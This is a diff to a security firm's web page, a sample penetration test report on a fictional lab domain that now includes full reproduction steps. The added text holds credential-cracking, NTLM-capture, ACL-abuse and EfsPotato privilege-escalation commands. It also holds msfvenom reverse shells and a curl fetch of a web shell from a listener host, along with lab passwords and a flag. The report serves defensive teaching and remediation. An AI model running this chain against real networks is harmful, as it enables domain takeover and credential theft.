@@ -6,7 +6,7 @@
     <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' https://challenges.cloudflare.com; style-src 'self' https://cdnjs.cloudflare.com; font-src 'self' https://cdnjs.cloudflare.com; img-src 'self' data:; connect-src 'self' https://formspree.io https://hacker-news.firebaseio.com; frame-src https://challenges.cloudflare.com; form-action 'self' https://formspree.io; base-uri 'self'; object-src 'none'; upgrade-insecure-requests">
     <meta name="referrer" content="strict-origin-when-cross-origin">
     <title>Sample Report: Acme Municipality | White Rabbit Security</title>
-    <meta name="description" content="Anonymized sample internal penetration test report for a fictional client (Acme Municipality).">
+    <meta name="description" content="Sample internal penetration test report for a fictional client (Acme Municipality).">
     <meta name="theme-color" content="#060b13">
     <link rel="canonical" href="https://whiterabbitsecurity.app/example-reports/acme-municipality/">
     <link rel="icon" href="/img/favicon-32.png" type="image/png" sizes="32x32">
@@ -15,14 +15,14 @@
     <meta property="og:site_name" content="White Rabbit Security">
     <meta property="og:locale" content="en_US">
     <meta property="og:title" content="Sample Report: Acme Municipality | White Rabbit Security">
-    <meta property="og:description" content="Anonymized sample internal penetration test report for a fictional client (Acme Municipality).">
+    <meta property="og:description" content="Sample internal penetration test report for a fictional client (Acme Municipality).">
     <meta property="og:type" content="article">
     <meta property="og:url" content="https://whiterabbitsecurity.app/example-reports/acme-municipality/">
     <meta property="og:image" content="https://whiterabbitsecurity.app/wrs.jpg">
     <meta property="og:image:alt" content="White Rabbit Security crest">
     <meta name="twitter:card" content="summary">
     <meta name="twitter:title" content="Sample Report: Acme Municipality | White Rabbit Security">
-    <meta name="twitter:description" content="Anonymized sample internal penetration test report for a fictional client (Acme Municipality).">
+    <meta name="twitter:description" content="Sample internal penetration test report for a fictional client (Acme Municipality).">
     <meta name="twitter:image" content="https://whiterabbitsecurity.app/wrs.jpg">
     <link rel="stylesheet" href="/css/style.css">
     <link rel="stylesheet" href="/css/reports.css">
@@ -51,23 +51,23 @@
         </header>
 
         <section class="services report-body">
-            <div class="report-disclaimer" role="note"><p><strong>Sample report &mdash; anonymized demonstration data.</strong> This report was produced against an authorized training lab, not a client engagement. The organization name is fictional, and all IP addresses, hostnames, domain names, usernames, passwords, hashes, and lab flags have been removed. Structure, methodology, finding titles, CVSS ratings, impact, and remediation are preserved to show what a WRS report contains.</p></div>
+            <div class="report-disclaimer" role="note"><p><strong>Sample report &mdash; lab demonstration data.</strong> This report was produced against an authorized training lab, not a client engagement. The client name is fictional; the domain, hosts, accounts, passwords, and lab flags below are the fictional lab values from my test notes. Structure, methodology, finding titles, CVSS ratings, impact, and remediation are preserved to show what a WRS report contains.</p></div>
 
             <div class="service-card prose-card">
                 <h2 class="report-h2">Engagement <span class="highlight">Overview</span></h2>
                 <dl class="report-meta">
                     <dt>Client</dt><dd>Acme Municipality (fictional)</dd>
                     <dt>Assessment type</dt><dd>Internal Network Penetration Test</dd>
-                    <dt>Scope</dt><dd>One municipal Active Directory domain and its Domain Controller (identifiers withheld).</dd>
+                    <dt>Scope</dt><dd>city.local: DC-CC.city.local (10.0.19.156, later reached at 10.0.16.203), Windows Server 2019 with IIS 10.0</dd>
                     <dt>Starting position</dt><dd>Internal network access over VPN, no credentials</dd>
                     <dt>Outcome</dt><dd>SYSTEM on the Domain Controller (full domain compromise)</dd>
-                    <dt>Prepared by</dt><dd>White Rabbit Security</dd>
+                    <dt>Prepared by</dt><dd>N3o-Qwerty, White Rabbit Security</dd>
                 </dl>
             </div>
 
             <div class="service-card prose-card">
                 <h2 class="report-h2">Executive <span class="highlight">Summary</span></h2>
-                <p>White Rabbit Security performed an internal penetration test of Acme Municipality&rsquo;s Active Directory environment starting from network-level access with no credentials. Service account credentials observed on the network, weak and reused passwords, and over-permissioned delegation rights were chained to code execution on the Domain Controller and escalation to SYSTEM. <strong>The assessment demonstrated full domain compromise.</strong></p>
+                <p>I performed an internal penetration test of Acme Municipality&rsquo;s city.local domain, starting from VPN access with no credentials. The City Hall web application on DC-CC made the server authenticate to the Domain Controller, and I recovered the <code>svc_services_portal</code> service account password from that traffic. From there, weak passwords, a Kerberoastable account, a writable share that gave up <code>jon.peters</code>&rsquo; NTLMv2 response, and a saved credential for <code>emma.hayes</code> led to control of OU=CityOps. With that control I took over <code>sam.brooks</code> and recovered the user flag. My notes stop at the user flag, so the steps after that point, through code execution on the IIS site and escalation to SYSTEM, follow the City Council walkthrough I saved with my notes. The test ended with SYSTEM on the Domain Controller.</p>
                 <div class="sev-summary">
                     <div class="sev-tile sev-critical"><span class="sev-count">1</span><span class="sev-label">Critical</span></div>
                     <div class="sev-tile sev-high"><span class="sev-count">4</span><span class="sev-label">High</span></div>
@@ -75,7 +75,7 @@
                     <div class="sev-tile sev-low"><span class="sev-count">0</span><span class="sev-label">Low</span></div>
                 </div>
                 <h3 class="report-h3">Strengths</h3>
-                <p>SMB signing was enforced on the Domain Controller, and guest access to file shares was not available, which limited unauthenticated relay and enumeration.</p>
+                <p>SMB signing was enforced on the Domain Controller, and guest access to file shares was not available, which limited unauthenticated relay and share listing.</p>
                 <h3 class="report-h3">Weaknesses</h3>
                 <p>Weak, guessable, and reused passwords; service credentials recoverable from network traffic; over-permissioned OU delegation; and a web application with a writable web root running on a Domain Controller together allowed a full chain from network access to SYSTEM.</p>
             </div>
@@ -84,15 +84,15 @@
                 <h2 class="report-h2">Findings <span class="highlight">Overview</span></h2>
                 <div class="table-wrap">
                 <table class="findings-table">
-                    <thead><tr><th scope="col">ID</th><th scope="col">Finding</th><th scope="col">Severity</th><th scope="col">CVSS v3.1</th></tr></thead>
+                    <thead><tr><th scope="col">ID</th><th scope="col">Finding</th><th scope="col">Severity</th><th scope="col">CVSS v3.1</th><th scope="col">Affected asset</th></tr></thead>
                     <tbody>
-                        <tr><td>A-01</td><td><a href="#a-01">Full Domain Compromise via SeImpersonate Token-Impersonation Escalation to SYSTEM on the Domain Controller</a></td><td><span class="sev-badge sev-critical">Critical</span></td><td>9.9</td></tr>
-                        <tr><td>A-02</td><td><a href="#a-02">Over-Permissioned ACL (GenericAll on a Delegated OU) Enables Account Relocation and Takeover</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.8</td></tr>
-                        <tr><td>A-03</td><td><a href="#a-03">Writable IIS Webroot Allows Code Execution as Application-Pool Identity</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.8</td></tr>
-                        <tr><td>A-04</td><td><a href="#a-04">Weak and Reused Passwords Across Domain Accounts</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.1</td></tr>
-                        <tr><td>A-05</td><td><a href="#a-05">Service Account Credentials Recoverable from Network Traffic</a></td><td><span class="sev-badge sev-high">High</span></td><td>7.1</td></tr>
-                        <tr><td>A-06</td><td><a href="#a-06">Kerberoastable Service Accounts with Crackable Passwords</a></td><td><span class="sev-badge sev-medium">Medium</span></td><td>6.5</td></tr>
-                        <tr><td>A-07</td><td><a href="#a-07">Writable SMB Share Enables NTLMv2 Coercion and Credential Theft</a></td><td><span class="sev-badge sev-medium">Medium</span></td><td>5.7</td></tr>
+                        <tr><td>A-01</td><td><a href="#a-01">Full Domain Compromise via SeImpersonate Token-Impersonation Escalation to SYSTEM on the Domain Controller</a></td><td><span class="sev-badge sev-critical">Critical</span></td><td>9.9</td><td>DC-CC.city.local</td></tr>
+                        <tr><td>A-02</td><td><a href="#a-02">Over-Permissioned ACL (GenericAll on a Delegated OU) Enables Account Relocation and Takeover</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.8</td><td>city.local, OU=CityOps,DC=city,DC=local</td></tr>
+                        <tr><td>A-03</td><td><a href="#a-03">Writable IIS Webroot Allows Code Execution as Application-Pool Identity</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.8</td><td>DC-CC.city.local, C:\inetpub\wwwroot</td></tr>
+                        <tr><td>A-04</td><td><a href="#a-04">Weak and Reused Passwords Across Domain Accounts</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.1</td><td>city.local domain</td></tr>
+                        <tr><td>A-05</td><td><a href="#a-05">Service Account Credentials Recoverable from Network Traffic</a></td><td><span class="sev-badge sev-high">High</span></td><td>7.1</td><td>DC-CC (10.0.19.156), City Hall portal on tcp/80</td></tr>
+                        <tr><td>A-06</td><td><a href="#a-06">Kerberoastable Service Accounts with Crackable Passwords</a></td><td><span class="sev-badge sev-medium">Medium</span></td><td>6.5</td><td>DC-CC (10.0.19.156 / 10.0.16.203)</td></tr>
+                        <tr><td>A-07</td><td><a href="#a-07">Writable SMB Share Enables NTLMv2 Coercion and Credential Theft</a></td><td><span class="sev-badge sev-medium">Medium</span></td><td>5.7</td><td>DC-CC, \\DC-CC\Uploads and \\DC-CC\Important</td></tr>
                     </tbody>
                 </table>
                 </div>
@@ -102,25 +102,48 @@
             <div class="service-card prose-card">
                 <h2 class="report-h2">Methodology</h2>
                 <ol class="report-steps">
-                    <li><strong>Reconnaissance &amp; enumeration.</strong> Service discovery against in-scope hosts, then directory enumeration over whichever management protocols were reachable.</li>
-                    <li><strong>Attack-path analysis.</strong> Directory objects, group memberships, and access-control entries were graphed to find privilege paths from the starting account.</li>
-                    <li><strong>Exploitation.</strong> Each candidate path was validated manually and only to the extent needed to prove impact.</li>
-                    <li><strong>Impact validation.</strong> The highest privilege reached was confirmed and documented with evidence; no production data was altered beyond what proof required.</li>
-                    <li><strong>Reporting.</strong> Findings were rated with CVSS v3.1 and paired with prioritized, actionable remediation.</li>
+                    <li><strong>Reconnaissance and service discovery.</strong> I scanned the Domain Controller, reviewed the web application on port 80, and checked SMB for guest access.</li>
+                    <li><strong>Privilege-path analysis.</strong> I collected directory objects, group memberships, and access-control entries with the accounts I recovered, and graphed them in BloodHound.</li>
+                    <li><strong>Path validation.</strong> I tested each candidate path by hand, only as far as needed to prove impact.</li>
+                    <li><strong>Impact validation.</strong> I confirmed the highest privilege reached and recorded the evidence. No data was changed beyond what the proof required.</li>
+                    <li><strong>Reporting.</strong> I rated each finding with CVSS v3.1 and paired it with remediation steps in priority order.</li>
                 </ol>
             </div>
 
             <div class="service-card prose-card">
-                <h2 class="report-h2">Attack <span class="highlight">Narrative</span></h2>
+                <h2 class="report-h2">Attack <span class="highlight">Path</span></h2>
+                <p>Steps 1 to 7 come from my notes. My notes end after the user flag, so steps 8 to 10 follow the <a href="https://blog.wirehawksecurity.com/posts/city-council/">City Council walkthrough</a> I saved with my notes.</p>
                 <ol class="report-steps">
-                    <li>An internal application was observed authenticating to the directory over an interceptable channel, exposing a service account credential.</li>
-                    <li>With a foothold account, directory enumeration revealed weak, guessable, and reused passwords and Kerberoastable service accounts whose tickets could be cracked offline.</li>
-                    <li>A writable file share was used to coerce NTLMv2 authentication from a user who browsed it, and the captured response was cracked offline.</li>
-                    <li>One compromised account held GenericAll over an organizational unit. Accounts were moved into that OU and taken over through the inherited rights.</li>
-                    <li>A compromised operational account had write access to the web root of an IIS site hosted on the Domain Controller. Planted server-side code ran as the application-pool identity.</li>
-                    <li>That identity held SeImpersonatePrivilege, which was abused with a token-impersonation (&ldquo;potato&rdquo;-class) technique to obtain SYSTEM on the Domain Controller.</li>
+                    <li><strong>Recover the portal service account (A-05).</strong> The City Hall portal on port 80 listed staff names. When a request was submitted, the server connected to the Domain Controller, and Wireshark showed the LDAP bind for <code>svc_services_portal</code> with the password <code>PortAl1337</code>.</li>
+                    <li><strong>List the domain.</strong> With that account I collected BloodHound data and exported the 14 domain users over LDAP.</li>
+                    <li><strong>Kerberoast clerk.john (A-06).</strong> <code>clerk.john</code> had the SPN HTTP/clerkjohn.city.local. I requested its ticket as <code>svc_services_portal</code> and cracked it to <code>clerkhill</code>.</li>
+                    <li><strong>Coerce jon.peters (A-07).</strong> <code>clerk.john</code> could write to the Uploads share. I generated coercion files with ntlm_theft, uploaded them while running Responder on tun0, and captured an NTLMv2 response for <code>jon.peters</code>, which cracked to <code>1234heresjonny</code>.</li>
+                    <li><strong>Targeted Kerberoasting as jon.peters (A-06, A-04).</strong> This returned tickets for <code>maria.clerk</code> (<code>mariadbzt1221</code>) and <code>nina.soto</code> (<code>123nina321</code>), plus <code>paul.roberts</code> and <code>clerk.john</code>.</li>
+                    <li><strong>Recover emma.hayes from a saved credential.</strong> From a backup of <code>clerk.john</code>&rsquo;s profile, I decrypted the DPAPI master key with <code>clerkhill</code> and then a saved domain credential for <code>city.local\emma.hayes</code>, <code>!Gemma4James!</code>.</li>
+                    <li><strong>Control OU=CityOps and take over sam.brooks (A-02).</strong> <code>emma.hayes</code> granted itself GenericAll on OU=CityOps. I reset <code>sam.brooks</code> to <code>HackSmarter123</code>, cleared its ACCOUNTDISABLE flag, and logged in over WinRM, where I read the user flag <code>FLAG[UncLeSaMwasheRe]</code>.</li>
+                    <li><strong>Move web_admin (A-02, walkthrough).</strong> With GenericAll on OU=CityOps, <code>emma.hayes</code> rewrote the distinguished name of <code>web_admin</code> to move it from OU=Quarantine into OU=CityOps, then reset its password.</li>
+                    <li><strong>Web shell on IIS (A-03, walkthrough).</strong> WinRM was not available for <code>web_admin</code>, so RunasCs was used from the <code>sam.brooks</code> session to get a shell as <code>web_admin</code>. An ASPX shell was then written to <code>C:\inetpub\wwwroot</code> and opened through the IIS site, giving a shell as the application-pool identity.</li>
+                    <li><strong>SYSTEM on DC-CC (A-01, walkthrough).</strong> The application-pool identity held SeImpersonatePrivilege, and EfsPotato was used to reach NT AUTHORITY\SYSTEM on the Domain Controller and the root flag.</li>
                 </ol>
-                <p class="report-note">This sample is based on a public training lab. Parts of the later escalation chain were confirmed against community-published walkthroughs of the same lab; it is presented here as a methodology and reporting example, not as original research.</p>
+                <h4>Key commands</h4>
+                <pre class="code-block"><code>nxc ldap 10.0.19.156 -u svc_services_portal -p PortAl1337 --bloodhound --collection all \ 
+    --dns-server 10.0.19.156
+python3 GetUserSPNs.py 'city.local/svc_services_portal':'PortAl1337' -dc-ip 10.0.19.156 -request
+nxc smb 10.0.19.156 -u 'clerk.john' -p 'clerkhill' --shares
+python3 ntlm_theft.py -g all -s 10.1.134.65 -f Important
+responder -I tun0
+john --wordlist=/usr/share/wordlists/rockyou.txt jon.peters.hash
+targetedKerberoast.py -v -d 'city.local' -u 'jon.peters' -p '1234heresjonny'
+dpapi.py credential -file \ 
+    clerk_john/AppData/Roaming/Microsoft/Credentials/03128079C6E14F37F5AEBDD69E344291 -key \ 
+    0xedfc873c4b843cb27b48cb55d829bc24c8d2be3fd50ce2aa7ba72b8da6ec65afd41412dfecd16f38a120cadf4089dabb9a1817874e37bbf0d6861117a39dfbbd
+bloodyAD --host DC-CC.city.local -d city.local --dc-ip 10.0.16.203 -u emma.hayes -p \ 
+    '!Gemma4James!' add genericAll 'OU=CityOps,DC=city,DC=local' 'emma.hayes'
+bloodyAD --host DC-CC.city.local -d city.local --dc-ip 10.0.16.203 -u emma.hayes -p \ 
+    '!Gemma4James!' set password 'sam.brooks' 'HackSmarter123'
+bloodyAD --host DC-CC.city.local -d city.local --dc-ip 10.0.16.203 -u emma.hayes -p \ 
+    '!Gemma4James!' remove uac 'sam.brooks' -f ACCOUNTDISABLE
+evil-winrm -i 10.0.16.203 -u sam.brooks -p 'HackSmarter123'</code></pre>
             </div>
 
             <h2 class="section-title">Detailed <span class="highlight">Findings</span></h2>
@@ -130,105 +153,282 @@
                     <span class="sev-badge sev-critical">Critical</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 9.9 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> DC-CC.city.local</p>
                 <h4>Description</h4>
-                <p>The application-pool identity on the Domain Controller held SeImpersonatePrivilege, which was abused with a known token-impersonation technique to obtain SYSTEM.</p>
+                <p>The application-pool identity reached through the web shell (A-03) held SeImpersonatePrivilege. EfsPotato was used to escalate from that identity to NT AUTHORITY\SYSTEM on DC-CC.</p>
                 <h4>Impact</h4>
-                <p>SYSTEM on a Domain Controller is equivalent to full control of the domain, including every account secret.</p>
+                <p>SYSTEM on a Domain Controller is equivalent to full control of the domain, including every account secret and the ability to forge tickets.</p>
                 <h4>Remediation</h4>
-                <p>Remove SeImpersonatePrivilege from IIS/app-pool and other service accounts that do not require it; run web workloads off Domain Controllers; apply current potato/rogue-impersonation mitigations and EDR detections for known potato binaries; treat any confirmed SYSTEM on a DC as a full domain compromise and rotate KRBTGT twice plus privileged credentials.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <p>Remove SeImpersonatePrivilege from IIS/app-pool and other service accounts that do not require it; run web workloads off Domain Controllers; apply current potato-style impersonation mitigations and EDR detections for known privilege-escalation binaries; treat any confirmed SYSTEM on a DC as a full domain compromise and rotate KRBTGT twice plus privileged credentials.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <p class="report-note">My notes end after the user flag and do not include this step. The commands below are from the City Council walkthrough I saved with my notes. They come from that author's run of the lab, so they use its DC address (10.1.140.119) and listener address (10.200.47.7). The walkthrough shows root.txt on the Administrator desktop but not its value.</p>
+                <p>Check the privileges of the application-pool identity:</p>
+                <pre class="code-block"><code>whoami /priv
+SeImpersonatePrivilege        Impersonate a client after authentication Enabled</code></pre>
+                <p>Upload the EfsPotato source through the <code>sam.brooks</code> session, then compile and run it from the application-pool shell:</p>
+                <pre class="code-block"><code>C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe -target:exe -optimize `
+    -out:EfsPotato.exe EfsPotato.cs
+
+.\EfsPotato.exe whoami
+[+] Current user: IIS APPPOOL\DefaultAppPool
+[+] Pipe: \pipe\lsarpc
+[!] binding ok (handle=140da10)
+[+] Get Token: 816
+[!] process with pid: 2808 created.
+==============================
+nt authority\system</code></pre>
+                <p>Build a 64-bit reverse shell, upload it to <code>C:\Temp</code>, and launch it with EfsPotato to get a SYSTEM shell, where root.txt is on the Administrator desktop:</p>
+                <pre class="code-block"><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.200.47.7 LPORT=1339 -f exe -o 0xB1rd.exe
+
+upload 0xB1rd.exe
+
+penelope -p 1339
+
+.\EfsPotato.exe 0xB1rd.exe</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://attack.mitre.org/techniques/T1134/001/">MITRE ATT&amp;CK T1134.001</a></li>
+                    <li><a href="https://blog.wirehawksecurity.com/posts/city-council/">Wirehawk Security: City Council walkthrough</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="a-02">
                 <div class="finding-head">
                     <h3>A-02: Over-Permissioned ACL (GenericAll on a Delegated OU) Enables Account Relocation and Takeover</h3>
                     <span class="sev-badge sev-high">High</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 8.8 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> city.local, OU=CityOps,DC=city,DC=local</p>
                 <h4>Description</h4>
-                <p>A compromised account held GenericAll over an operational organizational unit, allowing objects to be moved into it and taken over via inherited permissions.</p>
+                <p>After recovering <code>emma.hayes:!Gemma4James!</code>, I used bloodyAD to grant <code>emma.hayes</code> GenericAll on OU=CityOps. From there I reset the password of <code>sam.brooks</code> to <code>HackSmarter123</code>, cleared its ACCOUNTDISABLE flag, and logged in over WinRM to read the user flag. In the walkthrough I saved with my notes, the same OU right was later used to move <code>web_admin</code> from OU=Quarantine into OU=CityOps and reset its password, which opened the way to the IIS site.</p>
                 <h4>Impact</h4>
                 <p>Takeover of accounts with access to sensitive operational systems, including the account used in the next step.</p>
                 <h4>Remediation</h4>
                 <p>Audit and remove non-default GenericAll/GenericWrite/WriteDACL rights between ordinary accounts and OUs; apply tiered administration and least-privilege delegation; monitor for password-reset, OU moves (moddn), and ACL-change events on OUs that hold privileged or operational objects.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>bloodyAD --host DC-CC.city.local -d city.local --dc-ip 10.0.16.203 -u emma.hayes -p \ 
+    '!Gemma4James!' add genericAll 'OU=CityOps,DC=city,DC=local' 'emma.hayes'
+[+] emma.hayes has now GenericAll on OU=CityOps,DC=city,DC=local
+
+bloodyAD --host DC-CC.city.local -d city.local --dc-ip 10.0.16.203 -u emma.hayes -p \ 
+    '!Gemma4James!' set password 'sam.brooks' 'HackSmarter123'
+[+] Password changed successfully!
+
+bloodyAD --host DC-CC.city.local -d city.local --dc-ip 10.0.16.203 -u emma.hayes -p \ 
+    '!Gemma4James!' remove uac 'sam.brooks' -f ACCOUNTDISABLE
+[+] ['ACCOUNTDISABLE'] property flags removed from sam.brooks's userAccountControl
+
+evil-winrm -i 10.0.16.203 -u sam.brooks -p 'HackSmarter123'
+*Evil-WinRM* PS C:\Users\sam.brooks\Desktop&gt; type "C:/Users/sam.brooks/Desktop/user.txt"
+FLAG[UncLeSaMwasheRe]</code></pre>
+                <p>Later steps from the saved walkthrough, moving <code>web_admin</code> into the controlled OU and resetting its password. These commands use that run's DC address and the password it set. My working folder held a <code>move.ldif</code> file, but my notes do not record running it.</p>
+                <pre class="code-block"><code>impacket-dacledit -action 'write' -rights 'FullControl' -inheritance -principal 'emma.hayes' \
+    -target-dn 'OU=CITYOPS,DC=city,DC=local' 'city.local'/'emma.hayes':'!Gemma4James!'
+[*] DACL modified successfully!
+
+bloodyad --host 10.1.140.119 -d city.local -u 'emma.hayes' -p '!Gemma4James!' set object \
+    'CN=WEB ADMIN,OU=QUARANTINE,DC=CITY,DC=LOCAL' distinguishedName \
+    -v 'CN=WEB ADMIN,OU=CITYOPS,DC=CITY,DC=LOCAL'
+[+] CN=WEB ADMIN,OU=QUARANTINE,DC=CITY,DC=LOCAL's distinguishedName has been updated
+
+net rpc password 'web_admin' '0xB1rdWasHere1337!' -U 'city.local/emma.hayes%!Gemma4James!' \
+    -S 10.1.140.119
+
+nxc smb 10.1.140.119 -u 'web_admin' -p '0xB1rdWasHere1337!' --shares
+SMB  10.1.140.119  445  DC-CC  [+] city.local\web_admin:0xB1rdWasHere1337!</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://bloodhound.specterops.io/resources/edges/generic-all">BloodHound: GenericAll</a></li>
+                    <li><a href="https://attack.mitre.org/techniques/T1098/">MITRE ATT&amp;CK T1098</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="a-03">
                 <div class="finding-head">
                     <h3>A-03: Writable IIS Webroot Allows Code Execution as Application-Pool Identity</h3>
                     <span class="sev-badge sev-high">High</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 8.8 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> DC-CC.city.local (IIS 10.0), C:\inetpub\wwwroot</p>
                 <h4>Description</h4>
-                <p>An IIS site hosted on the Domain Controller had a web root writable by operational/helpdesk accounts, allowing server-side code to be uploaded and executed.</p>
+                <p>The IIS site on the Domain Controller had a web root that <code>web_admin</code> could write to. In the saved walkthrough, WinRM was not available for <code>web_admin</code>, so RunasCs was used from the <code>sam.brooks</code> session to start a reverse shell as <code>web_admin</code>. An ASPX shell was then placed in <code>C:\inetpub\wwwroot</code> and opened through the site, which gave a shell as the application-pool identity on the Domain Controller.</p>
                 <h4>Impact</h4>
                 <p>Code execution on the Domain Controller as the application-pool identity.</p>
                 <h4>Remediation</h4>
                 <p>Remove write access to inetpub/wwwroot from operational and helpdesk accounts; run the site from a non-DC host under a locked-down app-pool identity; enable IIS request filtering and application-pool isolation; monitor for unexpected .aspx/.ashx drops under the webroot.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <p>My notes stop at building a RunasCs binary and do not record the web shell. The commands below are from the saved walkthrough and use that run's addresses and <code>web_admin</code> password. My own build of RunasCs:</p>
+                <pre class="code-block"><code>GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -o RunasCs.exe n30.go</code></pre>
+                <p>From the walkthrough: build a reverse shell, upload RunasCs and the reverse shell through the <code>sam.brooks</code> session, compile RunasCs on the host, and start it as <code>web_admin</code>:</p>
+                <pre class="code-block"><code>msfvenom -p windows/shell_reverse_tcp LHOST=10.200.47.7 LPORT=1337 -f exe -o reverse.exe
+
+cd C:\Temp
+upload RunasCs.cs
+upload reverse.exe
+
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe -target:exe -optimize `
+    -out:RunasCs.exe RunasCs.cs
+
+penelope -p 1337
+
+.\RunasCs.exe 'web_admin' '0xB1rdWasHere1337!' reverse.exe
+
+whoami
+city\web_admin</code></pre>
+                <p>As <code>web_admin</code>, download an ASPX reverse shell into <code>C:\inetpub\wwwroot</code> and request it through the site to get a shell as the application-pool identity:</p>
+                <pre class="code-block"><code>python3 -m http.server 8081
+
+curl http://10.200.47.7:8081/shell.aspx -o shell.aspx
+
+penelope -p 1338
+
+http://10.1.140.119/shell.aspx</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://attack.mitre.org/techniques/T1505/003/">MITRE ATT&amp;CK T1505.003</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="a-04">
                 <div class="finding-head">
                     <h3>A-04: Weak and Reused Passwords Across Domain Accounts</h3>
                     <span class="sev-badge sev-high">High</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 8.1 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> city.local domain</p>
                 <h4>Description</h4>
-                <p>Multiple domain accounts used weak, predictable, or reused passwords, including predictable initial passwords that had never been changed.</p>
+                <p>Several accounts used weak passwords that fell quickly to a wordlist: <code>clerk.john:clerkhill</code>, <code>jon.peters:1234heresjonny</code>, <code>maria.clerk:mariadbzt1221</code>, and <code>nina.soto:123nina321</code>. The service account <code>svc_services_portal</code> used <code>PortAl1337</code>, and <code>emma.hayes</code> used <code>!Gemma4James!</code>, which I recovered from a saved credential in <code>clerk.john</code>&rsquo;s profile backup.</p>
                 <h4>Impact</h4>
-                <p>Password guessing and reuse gave access to several additional accounts and accelerated every later step.</p>
+                <p>Weak passwords gave access to several additional accounts and made every later step possible.</p>
                 <h4>Remediation</h4>
                 <p>Enforce a strong password policy (length &gt;= 15, banned-word/breached-password filtering), eliminate predictable &quot;initial&quot; passwords and require change-on-first-logon, and use long random machine-managed passwords (gMSA) for service accounts. Reset all affected accounts.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>john --wordlist=/usr/share/wordlists/rockyou.txt clerk.hash
+Loaded 1 password hash (krb5tgs, Kerberos 5 TGS-REP etype 23)
+clerkhill        (?)
+
+john --wordlist=/usr/share/wordlists/rockyou.txt jon.peters.hash
+# -&gt; 1234heresjonny
+
+nxc smb 10.0.16.203 -u 'maria.clerk' -p 'mariadbzt1221' --shares
+[+] city.local\maria.clerk:mariadbzt1221
+
+nxc smb 10.0.16.203 -u 'nina.soto' -p '123nina321' --shares
+[+] city.local\nina.soto:123nina321
+
+nxc smb 10.0.16.203 -u 'emma.hayes' -p '!Gemma4James!' --shares
+[+] city.local\emma.hayes:!Gemma4James!</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://pages.nist.gov/800-63-3/sp800-63b.html">NIST SP 800-63B</a></li>
+                    <li><a href="https://attack.mitre.org/techniques/T1110/">MITRE ATT&amp;CK T1110</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="a-05">
                 <div class="finding-head">
                     <h3>A-05: Service Account Credentials Recoverable from Network Traffic</h3>
                     <span class="sev-badge sev-high">High</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 7.1 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> DC-CC (10.0.19.156), City Hall portal (tcp/80) and LDAP (tcp/389)</p>
                 <h4>Description</h4>
-                <p>An internal application authenticated to the directory using a service account over an unprotected channel, so the credential could be recovered from network traffic.</p>
+                <p>The City Hall portal (&quot;City Hall - Your Local Government&quot;) sends requests that make the server authenticate to the Domain Controller. I captured that traffic in Wireshark, filtered on <code>dns.qry.name contains "city.local"</code>, and copied the LDAP bind entry as ASCII text. It contained <code>svc_services_portal</code> and the password <code>PortAl1337</code>. I confirmed the same exposure a second way, by pointing the DC name at my own host in the hosts file and listening on tcp/389 while submitting a portal request.</p>
                 <h4>Impact</h4>
-                <p>Immediate authenticated foothold in the domain without any prior credentials.</p>
+                <p>An authenticated foothold in the domain with no prior credentials.</p>
                 <h4>Remediation</h4>
                 <p>Never transmit service credentials over interceptable channels; enforce LDAPS/Channel Binding and signing, and use Kerberos rather than simple binds. Rotate the exposed service account password immediately, convert to a Group Managed Service Account (gMSA) where possible, and segment/monitor the application-to-DC path.</p>
